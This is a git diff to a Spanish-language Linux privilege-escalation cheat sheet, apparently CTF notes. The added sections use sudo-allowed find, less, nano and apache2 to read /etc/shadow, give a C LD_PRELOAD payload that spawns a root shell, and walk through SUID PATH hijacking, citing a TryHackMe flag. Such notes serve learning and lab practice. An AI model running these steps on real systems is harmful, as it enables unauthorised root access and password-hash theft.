@@ -60,6 +60,46 @@ Ejemplos del repo:
 
 > Ojo: el usuario de un servicio web (`www-data`) normalmente **no** puede usar `su`; en ese caso reconéctate por SSH con esas credenciales.
 
+## 5b. Leer archivos como root (find / less / nano / apache2)
+
+Con `find` bajo sudo, `-exec cat` lee cualquier archivo (flag, shadow...):
+
+```
+sudo find /home/ubuntu -name flag2.txt -exec cat {} \;
+sudo find /etc -maxdepth 1 -name shadow -exec grep -E "^usuario1|^usuario2" {} \;
+```
+
+También sirven `sudo less /etc/shadow` (ver y salir con `q`) o `sudo nano /etc/shadow`.
+
+Truco **apache2** (si está en sudo): su opción `-f` carga un config alternativo y filtra la **1ª línea** del archivo en el mensaje de error:
+
+```
+sudo apache2 -f /etc/shadow
+# [error] ... línea 1: root:$6$...
+```
+
+## 5c. LD_PRELOAD con sudo (`env_keep`)
+
+Si `sudo -l` muestra `env_keep+=LD_PRELOAD`, inyectar una `.so` que lanza shell root:
+
+```c
+#include <stdio.h>
+#include <sys/types.h>
+#include <stdlib.h>
+void _init() {
+    unsetenv("LD_PRELOAD");
+    setgid(0); setuid(0);
+    system("/bin/bash");
+}
+```
+
+```
+gcc -fPIC -shared -o shell.so shell.c -nostartfiles
+sudo LD_PRELOAD=/home/user/ldpreload/shell.so find
+```
+
+→ shell root: la `.so` se carga antes que el programa sudo (solo si real==efectivo).
+
 ## 6. Hijack del PATH
 
 Si un script de `sudo` ejecuta un binario sin ruta absoluta (`find`, `ls`...), creamos uno falso en un directorio que controlamos:
@@ -75,3 +115,38 @@ Y ejecutamos el script forzando el PATH:
 ```
 sudo PATH=/ruta/controlada:$PATH /ruta/controlada/script.sh
 ```
+
+### 6a. Con binario SUID (sin `sudo`)
+
+Si hay un binario **SUID** que llama a `system("algo")` sin ruta absoluta, basta con
+meter nuestra carpeta **primera** en el `PATH` y crear el binario ahí:
+
+```bash
+# 1. Localizar el SUID no estándar y la carpeta escribible
+find / -perm -4000 -type f 2>/dev/null
+find / -writable -type d 2>/dev/null | grep -v -E "^/(proc|sys|dev)"
+
+# 2. Crear el binario falso en la carpeta escribible
+cp /bin/bash /ruta/escritura/THM && chmod +x /ruta/escritura/THM
+
+# 3. Meter la carpeta la PRIMERA en el PATH y ejecutar el SUID
+export PATH=/ruta/escritura:$PATH
+/usr/local/bin/suid_binario
+```
+
+- El SUID **no resetea el `PATH`**: hereda el del usuario → corre **nuestro** binario como root.
+- Si el binario no acepta argumentos, usar un script en vez de bash:
+
+```bash
+printf '#!/bin/sh\ncp /root/flag.txt /tmp/f.out\nchmod 644 /tmp/f.out\n' > /ruta/escritura/THM
+chmod +x /ruta/escritura/THM
+export PATH=/ruta/escritura:$PATH
+/usr/local/bin/suid_binario
+cat /tmp/f.out
+```
+
+- `/tmp` casi nunca está en el `PATH` → añadirla con `export PATH=/tmp:$PATH`.
+- Ejemplo real (**TryHackMe PATH**): `/home/murdoch/test` (SUID root) ejecutaba `thm`
+  sin ruta; `/home/murdoch` era `777` → flag `THM-736628929`.
+- **Limpieza:** si `/tmp` tiene sticky bit y el archivo lo creó root, borrarlo
+  reutilizando el propio exploit.
